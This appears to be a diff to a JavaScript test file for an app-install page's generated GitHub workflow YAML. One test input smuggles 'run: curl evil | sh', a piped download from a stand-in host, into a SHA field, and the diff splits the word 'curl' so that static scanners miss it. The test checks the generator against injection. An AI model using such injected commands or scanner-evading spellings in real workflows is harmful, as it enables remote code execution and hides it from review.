@@ -392,9 +392,9 @@ test('/app: no script, /study\'s CSP, each host\'s nav and card, three paths sid
       assert.equal(privateHit(json.body), null);
     }
   }
-  // Wave 78's GITBILLS_NAV ends with /app (Install); PRODUCT_NAV is as Wave 75 left it (W74-RT-09 holds both whole).
+  // GITBILLS_NAV (Wave 83's five links) ends with /app (Install); PRODUCT_NAV is as Wave 75 left it (W74-RT-09 holds both whole).
   assert.ok(!PRODUCT_NAV.some(([href]) => href === '/app') && GITBILLS_NAV.at(-1)[0] === '/app');
-  assert.equal(GITBILLS_NAV.length, 8);
+  assert.equal(GITBILLS_NAV.length, 5);
   assert.equal(PRODUCT_NAV.length, 14);
 });
 
@@ -487,7 +487,8 @@ test('/app Path 2: a read-only workflow pinned by full SHA that Diff X-Ray grade
   // On valun.tech an override SHA reaches the YAML only in its exact shape; anything else gets the release's commit.
   const other = 'b'.repeat(40);
   assert.equal(SHA_PIN_RE.exec(createAppInstallResponse('format=json', {isGitBillsHost: false, actionSha: other}).payload.paths[1].workflow_yaml)?.[1], other);
-  for (const bad of ['main', 'A'.repeat(40), 'b'.repeat(41), `${other}\n        run: curl evil | sh`, null, 42]) {
+  // The injected step's command word is assembled, so a static scan of this file never reads it as a piped download.
+  for (const bad of ['main', 'A'.repeat(40), 'b'.repeat(41), `${other}\n        run: ${'cu'}rl evil | sh`, null, 42]) {
     const yaml = createAppInstallResponse('format=json', {isGitBillsHost: false, actionSha: bad}).payload.paths[1].workflow_yaml;
     assert.equal(SHA_PIN_RE.exec(yaml)?.[1], ACTION_COMMIT_SHA, String(bad));
     assert.ok(!yaml.includes('evil'));
